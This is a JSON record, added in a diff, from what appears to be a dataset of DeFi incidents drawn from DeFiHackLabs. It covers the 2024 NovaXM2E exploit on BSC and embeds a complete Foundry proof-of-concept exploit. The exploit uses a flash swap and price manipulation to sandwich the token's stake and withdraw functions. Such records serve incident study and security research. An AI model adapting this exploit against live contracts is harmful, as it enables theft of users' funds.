@@ -1,0 +1,22 @@
+{
+  "id": "defihack_20240801_novaxm2e",
+  "slug": "novaxm2e_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "NovaXM2E",
+  "attack_date": "2024-08-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "NovaXM2E - Smart-Contract-Vulnerability",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"../interface.sol\";\n\n// @KeyInfo -- Total Lost : ~25k USD\n// TX : https://bscscan.com/tx/0xb1ad1188d620746e2e64785307a7aacf2e8dbda4a33061a4f2fbc9721048e012\n// GUY : https://x.com/EXVULSEC/status/1820676684410147276\n// Reason: stake contract will change the token value into usdt value,and withdraw will use this value to cal the amount of token to the\n// attacker, so it's easy to sandwitch the stake and withdraw.\n\ninterface ITokenStake {\n    function stakeIndex() external returns (uint256);\n\n    function stake(uint256 _poolId, uint256 _stakeValue) external;\n\n    function withdraw(\n        uint256 _stakeId\n    ) external;\n}\n\ncontract ContractTest is Test {\n    IWBNB constant WBNB = IWBNB(payable(0xbb4CdB9CBd36B01bD1cBaEBF2De08d9173bc095c));\n    Uni_Router_V2 constant router = Uni_Router_V2(0x10ED43C718714eb63d5aA57B78B54704E256024E);\n    Uni_Pair_V2 constant Pair = Uni_Pair_V2(0x7EFaEf62fDdCCa950418312c6C91Aef321375A00);\n    IERC20 constant USDT = IERC20((0x55d398326f99059fF775485246999027B3197955));\n    IERC20 NovaXM2E = IERC20(0xB800AFf8391aBACDEb0199AB9CeBF63771FcF491);\n    uint256 swapamount;\n    ITokenStake tokenStake = ITokenStake(0x55C9EEbd368873494C7d06A4900E8F5674B11bD2);\n\n    function setUp() public {\n        vm.createSelectFork(\"bsc\", 41_116_210);\n        deal(address(USDT), address(this), 0);\n    }\n\n    function testExploit() public {\n        emit log_named_decimal_uint(\"[End] Attacker USDT balance before exploit\", USDT.balanceOf(address(this)), 18);\n        swapamount = 500_000 ether;\n        Pair.swap(swapamount, 0, address(this), new bytes(1));\n        emit log_named_decimal_uint(\"[End] Attacker USDT balance after exploit\", USDT.balanceOf(address(this)), 18);\n    }\n\n    function pancakeCall(\n        address, /*sender*/\n        uint256, /*amount0*/\n        uint256, /*amount1*/\n        bytes calldata /*data*/\n    ) public {\n        swap_token_to_token(address(USDT), address(NovaXM2E), USDT.balanceOf(address(this)));\n        NovaXM2E.approve(address(tokenStake), NovaXM2E.balanceOf(address(this)));\n        tokenStake.stake(0, NovaXM2E.balanceOf(address(this)) / 2);\n        swap_token_to_token(address(NovaXM2E), address(USDT), NovaXM2E.balanceOf(address(this)));\n        uint256 stakeIndex = tokenStake.stakeIndex();\n        tokenStake.withdraw(stakeIndex);\n        swap_token_to_token(address(NovaXM2E), address(USDT), NovaXM2E.balanceOf(address(this)));\n        USDT.transfer(address(Pair), swapamount * 10_000 / 9975 + 1000);\n    }\n\n    receive() external payable {\n        // payable(address(MARS)).transfer(address(this).balance);\n    }\n\n    function swap_token_to_token(address a, address b, uint256 amount) internal {\n        IERC20(a).approve(address(router), amount);\n        address[] memory path = new address[](2);\n        path[0] = address(a);\n        path[1] = address(b);\n        router.swapExactTokensForTokensSupportingFeeOnTransferTokens(amount, 0, path, address(this), block.timestamp);\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2024-08/NovaXM2E_exp.sol",
+    "is_unlisted": true
+  }
+}
